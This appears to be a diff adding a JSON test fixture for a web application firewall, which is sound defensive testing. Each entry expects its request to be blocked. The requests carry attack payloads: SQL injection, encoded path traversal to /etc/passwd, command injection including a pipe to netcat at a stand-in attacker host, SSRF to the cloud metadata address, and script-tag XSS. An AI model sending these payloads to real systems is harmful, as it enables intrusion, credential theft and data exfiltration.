@@ -1,0 +1,14 @@
+[
+  {"name":"sqli union select","method":"GET","path":"/api/items","query":"id=1%20UNION%20SELECT%20password%20FROM%20users","body":"","headers":{},"expect_blocked":true,"expect_rule":"sqli-union-select"},
+  {"name":"sqli boolean blind","method":"GET","path":"/api/items","query":"id=1%20AND%201=1","body":"","headers":{},"expect_blocked":true,"expect_rule":"sqli-boolean-blind"},
+  {"name":"sqli in json body","method":"POST","path":"/api/login","query":"","body":"{\"user\":\"admin\",\"pass\":\"' OR 1=1 --\"}","headers":{"Content-Type":"application/json"},"expect_blocked":true,"expect_rule":"sqli-body-keyword"},
+  {"name":"double encoded traversal","method":"GET","path":"/%252e%252e/%252e%252e/etc/passwd","query":"","body":"","headers":{},"expect_blocked":true,"expect_rule":"traversal-dotdot"},
+  {"name":"triple encoded traversal","method":"GET","path":"/%25252e%25252e/%25252e%25252e/etc/passwd","query":"","body":"","headers":{},"expect_blocked":true,"expect_rule":"traversal-dotdot"},
+  {"name":"backslash traversal","method":"GET","path":"/..\\\\..\\\\windows\\\\system32.ini","query":"","body":"","headers":{},"expect_blocked":true,"expect_rule":"traversal-dotdot"},
+  {"name":"cmdi semicolon","method":"GET","path":"/api/run","query":"cmd=;cat%20/etc/passwd","body":"","headers":{},"expect_blocked":true,"expect_rule":"cmdi-metachar"},
+  {"name":"cmdi pipe","method":"POST","path":"/api/run","query":"","body":"{\"cmd\":\"ls | nc attacker.com 4444\"}","headers":{"Content-Type":"application/json"},"expect_blocked":true,"expect_rule":"cmdi-metachar"},
+  {"name":"ssrf metadata ipv4","method":"POST","path":"/api/fetch","query":"","body":"{\"url\":\"http://169.254.169.254/latest/meta-data/\"}","headers":{"Content-Type":"application/json"},"expect_blocked":true,"expect_rule":"ssrf-metadata-ip"},
+  {"name":"ssrf metadata localhost","method":"POST","path":"/api/fetch","query":"","body":"{\"url\":\"http://127.0.0.1:8080/admin\"}","headers":{"Content-Type":"application/json"},"expect_blocked":true,"expect_rule":"ssrf-metadata-ip"},
+  {"name":"ssrf ipv6 mapped","method":"GET","path":"/api/fetch","query":"url=http://[::ffff:169.254.169.254]/latest/meta-data/","body":"","headers":{},"expect_blocked":true,"expect_rule":"ssrf-metadata-ip"},
+  {"name":"xss script tag in body","method":"POST","path":"/api/comments","query":"","body":"{\"text\":\"<script>alert(1)</script>\"}","headers":{"Content-Type":"application/json"},"expect_blocked":true,"expect_rule":"xss-script-tag"}
+]
